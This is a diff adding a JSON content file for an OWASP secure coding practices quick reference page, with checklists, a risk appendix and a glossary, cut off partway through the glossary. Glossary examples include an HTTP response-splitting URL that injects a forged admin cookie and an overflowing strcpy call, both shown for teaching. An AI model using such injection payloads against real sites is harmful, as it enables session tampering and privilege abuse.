@@ -1,0 +1,1318 @@
+{
+ "meta": {
+  "pageTitle": "Secure Coding Quick Guide",
+  "kicker": "OWASP",
+  "title": "Secure Coding Practices",
+  "subtitle": "Quick Reference Guide",
+  "quote": {
+   "text": "Generally, it is much less expensive to build secure software than to correct security issues after the software package has been completed, not to mention the costs that may be associated with a security breach.",
+   "emphasis": "much less expensive",
+   "author": "OWASP Secure Coding Practices",
+   "source": ""
+  }
+ },
+ "intro": {
+  "id": "introduction",
+  "title": "Introduction",
+  "html": "<p>This technology agnostic document defines a set of general software security coding practices, in a checklist format, that can be integrated into the software development lifecycle. Implementation of these practices will mitigate most common software vulnerabilities.</p> <p><span class=\"hl\">Generally, it is much less expensive to build secure software than to correct security issues after the software package has been completed, not to mention the costs that may be associated with a security breach.</span></p> <p>Securing critical software resources is more important than ever as the focus of attackers has steadily moved toward the application layer. A 2009 SANS study found that attacks against web applications constitute more than 60% of the total attack attempts observed on the Internet.</p> <p>When utilizing this guide, development teams should start by assessing the maturity of their secure software development lifecycle and the knowledge level of their development staff. Since this guide does not cover the details of how to implement each coding practice, developers will either need to have the prior knowledge or have sufficient resources available that provide the necessary guidance. This guide provides coding practices that can be translated into coding requirements without the need for the developer to have an in depth understanding of security vulnerabilities and exploits. However, other members of the development team should have the responsibility, adequate training, tools and resources to validate that the design and implementation of the entire system is secure.</p> </li> </ul>"
+ },
+ "checklist": {
+  "id": "checklist",
+  "title": "Secure Coding Practices Checklist",
+  "categories": [
+   {
+    "id": "input-validation",
+    "title": "Input validation",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M3 4h18l-7 8.5V19l-4 2v-8.5z\"/></svg>",
+    "items": [
+     "Conduct all input validation on a trusted system (server side not client side)",
+     "Identify all data sources and classify them into trusted and untrusted",
+     "Validate all data from untrusted sources (databases, file streams, etc)",
+     "Use a centralized input validation routine for the whole application",
+     "Specify character sets, such as UTF-8, for all input sources (canonicalization)",
+     "Encode input to a common character set before validating",
+     "All validation failures should result in input rejection",
+     "If the system supports UTF-8 extended character sets and validate after UTF-8 decoding is completed",
+     "Validate all client provided data before processing",
+     "Verify that protocol header values in both requests and responses contain only ASCII characters",
+     "Validate data from redirects",
+     "Validate for expected data types using an \"allow\" list rather than a \"deny\" list",
+     "Validate data range",
+     "Validate data length",
+     "If any potentially hazardous input must be allowed then implement additional controls",
+     "If the standard validation routine cannot address some inputs then use extra discrete checks",
+     "Utilize canonicalization to address obfuscation attacks"
+    ]
+   },
+   {
+    "id": "output-encoding",
+    "title": "Output encoding",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M8 7l-5 5 5 5M16 7l5 5-5 5M14 4l-4 16\"/></svg>",
+    "items": [
+     "Conduct all output encoding on a trusted system (server side not client side)",
+     "Utilize a standard, tested routine for each type of outbound encoding",
+     "Specify character sets, such as UTF-8, for all outputs",
+     "Contextually output encode all data returned to the client from untrusted sources",
+     "Ensure the output encoding is safe for all target systems",
+     "Contextually sanitize all output of un-trusted data to queries for SQL, XML, and LDAP",
+     "Sanitize all output of untrusted data to operating system commands"
+    ]
+   },
+   {
+    "id": "authentication-and-password-management",
+    "title": "Authentication and password management",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><circle cx=\"8\" cy=\"15\" r=\"4\"/><path d=\"M11 12l9-9M16 7l3 3M14 9l2 2\"/></svg>",
+    "items": [
+     "Require authentication for all pages and resources, except those specifically intended to be public",
+     "All authentication controls must be enforced on a trusted system",
+     "Establish and utilize standard, tested, authentication services whenever possible",
+     "Use a centralized implementation for all authentication controls, including libraries that call external authentication services",
+     "Segregate authentication logic from the resource being requested and use redirection to and from the centralized authentication control",
+     "All authentication controls should fail securely",
+     "All administrative and account management functions must be at least as secure as the primary authentication mechanism",
+     "If your application manages a credential store, use cryptographically strong one-way salted hashes",
+     "Password hashing must be implemented on a trusted system server side not client side)",
+     "Validate the authentication data only on completion of all data input",
+     "Authentication failure responses should not indicate which part of the authentication data was incorrect",
+     "Utilize authentication for connections to external systems that involve sensitive information or functions",
+     "Authentication credentials for accessing services external to the application should be stored in a secure store",
+     "Use only HTTP POST requests to transmit authentication credentials",
+     "Only send non-temporary passwords over an encrypted connection or as encrypted data",
+     "Enforce password complexity requirements established by policy or regulation",
+     "Enforce password length requirements established by policy or regulation",
+     "Password entry should be obscured on the user's screen",
+     "Enforce account disabling after an established number of invalid login attempts",
+     "Password reset and changing operations require the same level of controls as account creation and authentication",
+     "Password reset questions should support sufficiently random answers",
+     "If using email based resets, only send email to a pre-registered address with a temporary link/password",
+     "Temporary passwords and links should have a short expiration time",
+     "Enforce the changing of temporary passwords on the next use",
+     "Notify users when a password reset occurs",
+     "Prevent password re-use",
+     "Passwords should be at least one day old before they can be changed, to prevent attacks on password re-use",
+     "Enforce password changes based on requirements established in policy or regulation, with the time between resets administratively controlled",
+     "Disable \"remember me\" functionality for password fields",
+     "The last use (successful or unsuccessful) of a user account should be reported to the user at their next successful login",
+     "Implement monitoring to identify attacks against multiple user accounts, utilizing the same password",
+     "Change all vendor-supplied default passwords and user IDs or disable the associated accounts",
+     "Re-authenticate users prior to performing critical operations",
+     "Use Multi-Factor Authentication for highly sensitive or high value transactional accounts",
+     "If using third party code for authentication, inspect the code carefully to ensure it is not affected by any malicious code"
+    ]
+   },
+   {
+    "id": "session-management",
+    "title": "Session management",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><circle cx=\"12\" cy=\"12\" r=\"9\"/><path d=\"M12 7v5l3 2\"/></svg>",
+    "items": [
+     "Use the server or framework’s session management controls. The application should recognize only these session identifiers as valid",
+     "Session identifier creation must always be done on a trusted system (server side not client side)",
+     "Session management controls should use well vetted algorithms that ensure sufficiently random session identifiers",
+     "Set the domain and path for cookies containing authenticated session identifiers to an appropriately restricted value for the site",
+     "Logout functionality should fully terminate the associated session or connection",
+     "Logout functionality should be available from all pages protected by authorization",
+     "Establish a session inactivity timeout that is as short as possible, based on balancing risk and business functional requirements",
+     "Disallow persistent logins and enforce periodic session terminations, even when the session is active",
+     "If a session was established before login, close that session and establish a new session after a successful login",
+     "Generate a new session identifier on any re-authentication",
+     "Do not allow concurrent logins with the same user ID",
+     "Do not expose session identifiers in URLs, error messages or logs",
+     "Implement appropriate access controls to protect server side session data from unauthorized access from other users of the server",
+     "Generate a new session identifier and deactivate the old one periodically",
+     "Generate a new session identifier if the connection security changes from HTTP to HTTPS, as can occur during authentication",
+     "Consistently utilize HTTPS rather than switching between HTTP to HTTPS",
+     "Supplement standard session management for sensitive server-side operations, like account management, by utilizing per-session strong random tokens or parameters",
+     "Supplement standard session management for highly sensitive or critical operations by utilizing per-request, as opposed to per-session, strong random tokens or parameters",
+     "Set the \"secure\" attribute for cookies transmitted over an TLS connection",
+     "Set cookies with the HttpOnly attribute, unless you specifically require client-side scripts within your application to read or set a cookie's value"
+    ]
+   },
+   {
+    "id": "access-control",
+    "title": "Access control",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><circle cx=\"9\" cy=\"8\" r=\"4\"/><path d=\"M2 21c0-4 3-6 7-6s7 2 7 6M17 11l2 2 4-4\"/></svg>",
+    "items": [
+     "Use only trusted system objects, e.g. server side session objects, for making access authorization decisions",
+     "Use a single site-wide component to check access authorization. This includes libraries that call external authorization services",
+     "Access controls should fail securely",
+     "Deny all access if the application cannot access its security configuration information",
+     "Enforce authorization controls on every request, including those made by server side scripts",
+     "Segregate privileged logic from other application code",
+     "Restrict access to files or other resources, including those outside the application's direct control, to only authorized users",
+     "Restrict access to protected URLs to only authorized users",
+     "Restrict access to protected functions to only authorized users",
+     "Restrict direct object references to only authorized users",
+     "Restrict access to services to only authorized users",
+     "Restrict access to application data to only authorized users",
+     "Restrict access to user and data attributes and policy information used by access controls",
+     "Restrict access security-relevant configuration information to only authorized users",
+     "Server side implementation and presentation layer representations of access control rules must match",
+     "If state data must be stored on the client, use encryption and integrity checking on the server side to detect state tampering",
+     "Enforce application logic flows to comply with business rules",
+     "Limit the number of transactions a single user or device can perform in a given period of time, low enough to deter automated attacks but above the actual business requirement",
+     "Use the \"referer\" header as a supplemental check only, it should never be the sole authorization check as it is can be spoofed",
+     "If long authenticated sessions are allowed, periodically re-validate a user’s authorization to ensure that their privileges have not changed and if they have, log the user out and force them to re-authenticate",
+     "Implement account auditing and enforce the disabling of unused accounts",
+     "The application must support disabling of accounts and terminating sessions when authorization ceases",
+     "Service accounts or accounts supporting connections to or from external systems should have the least privilege possible",
+     "Create an Access Control Policy to document an application's business rules, data types and access authorization criteria and/or processes so that access can be properly provisioned and controlled. This includes identifying access requirements for both the data and system resources"
+    ]
+   },
+   {
+    "id": "cryptographic-practices",
+    "title": "Cryptographic practices",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><rect x=\"4\" y=\"11\" width=\"16\" height=\"10\" rx=\"2\"/><path d=\"M8 11V7a4 4 0 018 0v4\"/></svg>",
+    "items": [
+     "All cryptographic functions used to protect secrets from the application user must be implemented on a trusted system",
+     "Protect secrets from unauthorized access",
+     "Cryptographic modules should fail securely",
+     "All random numbers, random file names, random GUIDs, and random strings should be generated using the cryptographic module’s approved random number generator",
+     "Cryptographic modules used by the application should be compliant to FIPS 140-2 or an equivalent standard",
+     "Establish and utilize a policy and process for how cryptographic keys will be managed"
+    ]
+   },
+   {
+    "id": "error-handling-and-logging",
+    "title": "Error handling and logging",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M6 3h8l5 5v13H6z\"/><path d=\"M14 3v5h5M9 13h7M9 17h7\"/></svg>",
+    "items": [
+     "Do not disclose sensitive information in error responses, including system details, session identifiers or account information",
+     "Use error handlers that do not display debugging or stack trace information",
+     "Implement generic error messages and use custom error pages",
+     "The application should handle application errors and not rely on the server configuration",
+     "Properly free allocated memory when error conditions occur",
+     "Error handling logic associated with security controls should deny access by default",
+     "All logging controls should be implemented on a trusted system",
+     "Logging controls should support both success and failure of specified security events",
+     "Ensure logs contain important log event data",
+     "Ensure log entries that include un-trusted data will not execute as code in the intended log viewing interface or software",
+     "Restrict access to logs to only authorized individuals",
+     "Utilize a central routine for all logging operations",
+     "Do not store sensitive information in logs, including unnecessary system details, session identifiers or passwords",
+     "Ensure that a mechanism exists to conduct log analysis",
+     "Log all input validation failures",
+     "Log all authentication attempts, especially failures",
+     "Log all access control failures",
+     "Log all apparent tampering events, including unexpected changes to state data",
+     "Log attempts to connect with invalid or expired session tokens",
+     "Log all system exceptions",
+     "Log all administrative functions, including changes to the security configuration settings",
+     "Log all backend TLS connection failures",
+     "Log cryptographic module failures",
+     "Use a cryptographic hash function to validate log entry integrity"
+    ]
+   },
+   {
+    "id": "data-protection",
+    "title": "Data protection",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M12 3l8 3v6c0 5-3.5 8-8 9-4.5-1-8-4-8-9V6z\"/><path d=\"M9 12l2 2 4-4\"/></svg>",
+    "items": [
+     "Implement least privilege, restrict users to only the functionality, data and system information that is required to perform their tasks",
+     "Protect all cached or temporary copies of sensitive data stored on the server from unauthorized access and purge those temporary working files a soon as they are no longer required.",
+     "Encrypt highly sensitive stored information, such as authentication verification data, even if on the server side",
+     "Protect server-side source-code from being downloaded by a user",
+     "Do not store passwords, connection strings or other sensitive information in clear text or in any non-cryptographically secure manner on the client side",
+     "Remove comments in user accessible production code that may reveal backend system or other sensitive information",
+     "Remove unnecessary application and system documentation as this can reveal useful information to attackers",
+     "Do not include sensitive information in HTTP GET request parameters",
+     "Disable auto complete features on forms expected to contain sensitive information, including authentication",
+     "Disable client side caching on pages containing sensitive information",
+     "The application should support the removal of sensitive data when that data is no longer required",
+     "Implement appropriate access controls for sensitive data stored on the server. This includes cached data, temporary files and data that should be accessible only by specific system users"
+    ]
+   },
+   {
+    "id": "communication-security",
+    "title": "Communication security",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M2 9a15 15 0 0120 0M5 12.5a10 10 0 0114 0M8.5 16a5 5 0 017 0\"/><circle cx=\"12\" cy=\"19.5\" r=\".8\"/></svg>",
+    "items": [
+     "Implement encryption for the transmission of all sensitive information. This should include TLS for protecting the connection and may be supplemented by discrete encryption of sensitive files or non-HTTP based connections",
+     "TLS certificates should be valid and have the correct domain name, not be expired, and be installed with intermediate certificates when required",
+     "Failed TLS connections should not fall back to an insecure connection",
+     "Utilize TLS connections for all content requiring authenticated access and for all other sensitive information",
+     "Utilize TLS for connections to external systems that involve sensitive information or functions",
+     "Utilize a single standard TLS implementation that is configured appropriately",
+     "Specify character encodings for all connections",
+     "Filter parameters containing sensitive information from the HTTP referer, when linking to external sites"
+    ]
+   },
+   {
+    "id": "system-configuration",
+    "title": "System configuration",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M4 6h10M18 6h2M4 12h4M12 12h8M4 18h12M20 18h0\"/><circle cx=\"16\" cy=\"6\" r=\"2\"/><circle cx=\"10\" cy=\"12\" r=\"2\"/><circle cx=\"18\" cy=\"18\" r=\"2\"/></svg>",
+    "items": [
+     "Ensure servers, frameworks and system components are running the latest approved version",
+     "Ensure servers, frameworks and system components have all patches issued for the version in use",
+     "Turn off directory listings",
+     "Restrict the web server, process and service accounts to the least privileges possible",
+     "When exceptions occur, fail securely",
+     "Remove all unnecessary functionality and files",
+     "Remove test code or any functionality not intended for production, prior to deployment",
+     "Prevent disclosure of your directory structure in the robots.txt file by placing directories not intended for public indexing into an isolated parent directory",
+     "Define which HTTP methods, Get or Post, the application will support and whether it will be handled differently in different pages in the application",
+     "Disable unnecessary HTTP methods",
+     "If the web server handles different versions of HTTP ensure that they are configured in a similar manner and ensure any differences are understood",
+     "Remove unnecessary information from HTTP response headers related to the OS, web-server version and application frameworks",
+     "The security configuration store for the application should be able to be output in human readable form to support auditing",
+     "Implement an asset management system and register system components and software in it",
+     "Isolate development environments from the production network and provide access only to authorized development and test groups",
+     "Implement a software change control system to manage and record changes to the code both in development and production"
+    ]
+   },
+   {
+    "id": "database-security",
+    "title": "Database security",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><ellipse cx=\"12\" cy=\"5\" rx=\"8\" ry=\"3\"/><path d=\"M4 5v14c0 1.7 3.6 3 8 3s8-1.3 8-3V5M4 12c0 1.7 3.6 3 8 3s8-1.3 8-3\"/></svg>",
+    "items": [
+     "Use strongly typed parameterized queries",
+     "Utilize input validation and output encoding and be sure to address meta characters. If these fail, do not run the database command",
+     "Ensure that variables are strongly typed",
+     "The application should use the lowest possible level of privilege when accessing the database",
+     "Use secure credentials for database access",
+     "Connection strings should not be hard coded within the application. Connection strings should be stored in a separate configuration file on a trusted system and they should be encrypted.",
+     "Use stored procedures to abstract data access and allow for the removal of permissions to the base tables in the database",
+     "Close the connection as soon as possible",
+     "Remove or change all default database administrative passwords",
+     "Turn off all unnecessary database functionality",
+     "Remove unnecessary default vendor content (for example sample schemas)",
+     "Disable any default accounts that are not required to support business requirements",
+     "The application should connect to the database with different credentials for every trust distinction (for example user, read-only user, guest, administrators)"
+    ]
+   },
+   {
+    "id": "file-management",
+    "title": "File management",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><path d=\"M3 6a2 2 0 012-2h4l2 3h8a2 2 0 012 2v9a2 2 0 01-2 2H5a2 2 0 01-2-2z\"/></svg>",
+    "items": [
+     "Do not pass user supplied data directly to any dynamic include function",
+     "Require authentication before allowing a file to be uploaded",
+     "Limit the type of files that can be uploaded to only those types that are needed for business purposes",
+     "Validate uploaded files are the expected type by checking file headers rather than by file extension",
+     "Do not save files in the same web context as the application",
+     "Prevent or restrict the uploading of any file that may be interpreted by the web server.",
+     "Turn off execution privileges on file upload directories",
+     "Implement safe uploading in UNIX by mounting the targeted file directory as a logical drive using the associated path or the chrooted environment",
+     "When referencing existing files, use an allow-list of allowed file names and types",
+     "Do not pass user supplied data into a dynamic redirect",
+     "Do not pass directory or file paths, use index values mapped to pre-defined list of paths",
+     "Never send the absolute file path to the client",
+     "Ensure application files and resources are read-only",
+     "Scan user uploaded files for viruses and malware"
+    ]
+   },
+   {
+    "id": "memory-management",
+    "title": "Memory management",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><rect x=\"6\" y=\"6\" width=\"12\" height=\"12\" rx=\"2\"/><rect x=\"9.5\" y=\"9.5\" width=\"5\" height=\"5\"/><path d=\"M9 2v4M15 2v4M9 18v4M15 18v4M2 9h4M2 15h4M18 9h4M18 15h4\"/></svg>",
+    "items": [
+     "Utilize input and output controls for untrusted data",
+     "Check that the buffer is as large as specified",
+     "When using functions that accept a number of bytes ensure that NULL terminatation is handled correctly",
+     "Check buffer boundaries if calling the function in a loop and protect against overflow",
+     "Truncate all input strings to a reasonable length before passing them to other functions",
+     "Specifically close resources, don’t rely on garbage collection",
+     "Use non-executable stacks when available",
+     "Avoid the use of known vulnerable functions",
+     "Properly free allocated memory upon the completion of functions and at all exit points",
+     "Overwrite any sensitive information stored in allocated memory at all exit points from the function"
+    ]
+   },
+   {
+    "id": "general-coding-practices",
+    "title": "General coding practices",
+    "icon": "<svg viewBox=\"0 0 24 24\" fill=\"none\" stroke=\"currentColor\" stroke-width=\"1.8\" stroke-linecap=\"round\" stroke-linejoin=\"round\" aria-hidden=\"true\"><rect x=\"3\" y=\"4\" width=\"18\" height=\"16\" rx=\"2\"/><path d=\"M7 10l3 2-3 2M13 15h4\"/></svg>",
+    "items": [
+     "Use tested and approved managed code rather than creating new unmanaged code for common tasks",
+     "Utilize task specific built-in APIs to conduct operating system tasks. Do not allow the application to issue commands directly to the Operating System, especially through the use of application initiated command shells",
+     "Use checksums or hashes to verify the integrity of interpreted code, libraries, executables, and configuration files",
+     "Utilize locking to prevent multiple simultaneous requests or use a synchronization mechanism to prevent race conditions",
+     "Protect shared variables and resources from inappropriate concurrent access",
+     "Explicitly initialize all your variables and other data stores, either during declaration or just before the first usage",
+     "In cases where the application must run with elevated privileges, raise privileges as late as possible, and drop them as soon as possible",
+     "Avoid calculation errors by understanding your programming language's underlying representation",
+     "Do not pass user supplied data to any dynamic execution function",
+     "Restrict users from generating new code or altering existing code",
+     "Review all secondary applications, third party code and libraries to determine business necessity and validate safe functionality",
+     "Implement safe updating using encrypted channels"
+    ]
+   }
+  ]
+ },
+ "appendices": [
+  {
+   "id": "appendix-a",
+   "letter": "A",
+   "nav": "Overview",
+   "title": "Appendix A: Software Security and Risk Principles Overview",
+   "kind": "html",
+   "html": "<p>Building secure software requires a basic understanding of security principles. While a comprehensive review of security principles is beyond the scope of this guide, a quick overview is provided.</p> <p>The goal of software security is to maintain the confidentiality, integrity, and availability of information resources in order to enable successful business operations. This goal is accomplished through the implementation of security controls. This guide focuses on the technical controls specific to mitigating the occurrence of common software vulnerabilities. While the primary focus is web applications and their supporting infrastructure, most of the guidance can be applied to any software deployment platform.</p> <p>It is helpful to understand what is meant by risk, in order to protect the business from unacceptable risks associated with its reliance on software. Risk is a combination of factors that threaten the success of the business. This can be described conceptually as follows: a threat agent interacts with a system, which may have a vulnerability that can be exploited in order to cause an impact. While this may seem like an abstract concept, think of it this way: a car burglar (threat agent) goes through a parking lot checking cars (the system) for unlocked doors (the vulnerability) and when they find one, they open the door (the exploit) and take whatever is inside (the impact). All of these factors play a role in secure software development.</p> <p>There is a fundamental difference between the approach taken by a development team and that taken by someone attacking an application. A development team typically approaches an application based on what it is intended to do. In other words, they are designing an application to perform specific tasks based on documented functional requirements and use cases. An attacker, on the other hand, is more interested in what an application can be made to do and operates on the principle that \"any action not specifically denied, is allowed\". To address this, some additional elements need to be integrated into the early stages of the software lifecycle. These new elements are <a href=\"#Security_Requirements\"><em>security requirements</em></a> and <a href=\"#Abuse_Case\"><em>abuse cases</em></a>. This guide is designed to help with identifying high level security requirements and addressing many common abuse scenarios.</p> <p>It is important for web development teams to understand that client side controls like client based input validation, hidden fields and interface controls (e.g., pull downs and radio buttons), provide little if any security benefit. An attacker can use tools like client side web proxies (e.g. OWASP ZAP, Burp) or network packet capture tools (e.g., WireShark) to analyze application traffic and submit custom built requests, bypassing the interface all together. Additionally, Flash, Java Applets and other client side objects can be decompiled and analyzed for flaws.</p> <p>Software security flaws can be introduced at any stage of the software development lifecycle, including:</p> <ul> <li> <p>Not identifying security requirements up front</p> </li> <li> <p>Creating conceptual designs that have logic errors</p> </li> <li> <p>Using poor coding practices that introduce technical vulnerabilities</p> </li> <li> <p>Deploying the software improperly</p> </li> <li> <p>Introducing flaws during maintenance or updating</p> </li> </ul> <p>Furthermore, it is important to understand that software vulnerabilities can have a scope beyond the software itself. Depending on the nature of the software, the vulnerability and the supporting infrastructure, the impacts of a successful exploitation can include compromises to any or all of the following:</p> <ul> <li> <p>The software and its associated information</p> </li> <li> <p>The operating systems of the associated servers</p> </li> <li> <p>The backend database</p> </li> <li> <p>Other applications in a shared environment</p> </li> <li> <p>The user's system</p> </li> <li> <p>Other software that the user interacts with</p> </li> </ul>"
+  },
+  {
+   "id": "appendix-b",
+   "letter": "B",
+   "nav": "Glossary",
+   "title": "Appendix B: Glossary",
+   "kind": "glossary",
+   "terms": [
+    {
+     "slug": "abuse-case",
+     "name": "Abuse case",
+     "html": "<p>Describes the intentional and unintentional misuses of the software. Abuse cases should challenge the assumptions of the system design.</p>",
+     "match": [
+      "Abuse case(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "access-control",
+     "name": "Access control",
+     "html": "<p>A set of controls that grant or deny a user, or other entity, access to a system resource. This is usually based on hierarchical roles and individual privileges within a role, but also includes system to system interactions.</p>",
+     "match": [
+      "Access control(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "account-disabling",
+     "name": "Account disabling",
+     "html": "<p>Account disabling after an established number of invalid login attempts (e.g., five attempts is common). The account must be disabled for a period of time sufficient to discourage brute force guessing of credentials, but not so long as to allow for a denial-of-service attack to be performed</p>",
+     "match": [
+      "Account disabling(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "allow-list-deny-list",
+     "name": "Allow list / deny list",
+     "html": "<p>Two ways to decide what is valid. An allow list (whitelist) names what is permitted and rejects everything else; a deny list (blacklist) names what is forbidden and accepts the rest. Allow lists are far harder to evade.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Allow list:  ^[A-Z]{2}$        # a country code: exactly two capital letters\nDeny list:   reject \"&lt;\" and \"'\"  # misses %3C, &amp;lt;, unicode look-alikes...</code></pre></div>",
+     "match": [
+      "[\"“]?(?:allow|deny)[\"”]?(?: |-)list",
+      "allow-list"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "application-logic-flow",
+     "name": "Application logic flow",
+     "html": "<p>The sequence of steps a business process must follow. The server, not the client, must enforce the order.</p><div class=\"ex\"><span class=\"exl\">Example</span>A shop must not let a client call \"confirm payment\" without a paid order, or skip an approval step by requesting the final URL directly. Store the state server-side and check it on every step.</div>",
+     "match": [
+      "application logic flows?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "ascii",
+     "name": "ASCII",
+     "html": "<p>The 7-bit character set (codes 0&ndash;127) used by HTTP protocol elements such as method names and header names.</p><div class=\"ex\"><span class=\"exl\">Example</span>A header value containing a line break (<code>%0d%0a</code>) is not plain ASCII text and can be used to inject extra headers (HTTP response splitting): <code>/go?next=/home%0d%0aSet-Cookie:%20admin=1</code>.</div>",
+     "match": [
+      "ASCII"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "authentication",
+     "name": "Authentication",
+     "html": "<p>A set of controls that are used to verify the identity of a user, or other entity, interacting with the software.</p><p>Authentication failure responses should not indicate which part of the authentication data was incorrect. For example, instead of \"Invalid username\" or \"Invalid password\", just use \"Invalid username and/or password\" for both. Error responses must be truly identical in both display and source code</p>",
+     "match": [
+      "Authentication(?:s|es)?",
+      "authenticat\\w+"
+     ]
+    },
+    {
+     "slug": "authorization",
+     "name": "Authorization",
+     "html": "<p>Deciding what an already-identified user or system is allowed to do. It is a separate question from authentication (\"who are you?\"): authorization asks \"are you allowed to do this?\" and must be checked on the server for every request.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Alice logs in                      -> authentication succeeds\nGET /admin/users                  -> 403 Forbidden (her role is \"customer\")\nGET /invoices/1043 (not hers)     -> 403 Forbidden (object belongs to someone else)</code></pre>\"Unauthorized\" in this sense means \"not permitted\", e.g. an action by a user whose access was revoked.</div>",
+     "match": [
+      "(?:un)?authori[sz]\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "autocomplete",
+     "name": "Autocomplete",
+     "html": "<p>A browser feature that stores and re-fills form values. On sensitive fields it can leave data on shared machines.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>&lt;input name=\"card\" autocomplete=\"off\"&gt;\n&lt;input type=\"password\" autocomplete=\"new-password\"&gt;</code></pre></div>",
+     "match": [
+      "auto complete"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "availability",
+     "name": "Availability",
+     "html": "<p>A measure of a system's accessibility and usability.</p>",
+     "match": [
+      "Availability(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "buffer-overflow",
+     "name": "Buffer overflow",
+     "html": "<p>Writing more data into a fixed-size memory area than it can hold, corrupting adjacent memory and potentially allowing code execution.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>char buf[8];\nstrcpy(buf, \"AAAAAAAAAAAA\");            // 13 bytes into 8: overflow\nsnprintf(buf, sizeof buf, \"%s\", in); // bounded</code></pre></div>",
+     "match": [
+      "buffer overflows?",
+      "buffer boundaries",
+      "buffers?",
+      "overflow"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "calculation-errors",
+     "name": "Calculation errors",
+     "html": "<p>Avoid calculation errors by understanding your programming language's underlying representation and how it interacts with numeric calculation. Pay close attention to byte size discrepancies, precision, signed/unsigned distinctions, truncation, conversion and casting between types, \"not-a-number\" calculations, and how your language handles numbers that are too large or too small for its underlying representation</p>",
+     "match": [
+      "Calculation errors(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "canonicalize",
+     "name": "Canonicalize",
+     "html": "<p>To reduce various encodings and representations of data to a single simple form.</p>",
+     "match": [
+      "Canonicalize(?:s|es)?",
+      "canonicali[sz]\\w*"
+     ]
+    },
+    {
+     "slug": "character-set",
+     "name": "Character set",
+     "html": "<p>The table that maps bytes to characters, also called the character encoding. Reading data with the wrong set silently changes its meaning.</p><div class=\"ex\"><span class=\"exl\">Example</span>The letter <code>&eacute;</code> is the two bytes <code>C3 A9</code> in UTF-8 but the single byte <code>E9</code> in ISO-8859-1. Declare the set explicitly, e.g. <code>Content-Type: text/html; charset=UTF-8</code>.</div>",
+     "match": [
+      "character (?:sets?|encodings?)"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "checksum",
+     "name": "Checksum",
+     "html": "<p>A short value computed from data so that any change can be detected. Cryptographic hashes make strong checksums.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>$ sha256sum app.jar\n$ npm ci        # verifies the \"integrity\" hashes recorded in package-lock.json</code></pre></div>",
+     "match": [
+      "checksums?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "chroot",
+     "name": "chroot",
+     "html": "<p>A UNIX mechanism that makes a directory appear as the root of the file system for a process, confining it to that subtree.</p><div class=\"ex\"><span class=\"exl\">Example</span>After <code>chroot /var/uploads</code> a process sees <code>/</code> as the upload folder and cannot open <code>/etc/passwd</code>.</div>",
+     "match": [
+      "chroot(?:ed)?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "client-provided-data",
+     "name": "Client provided data",
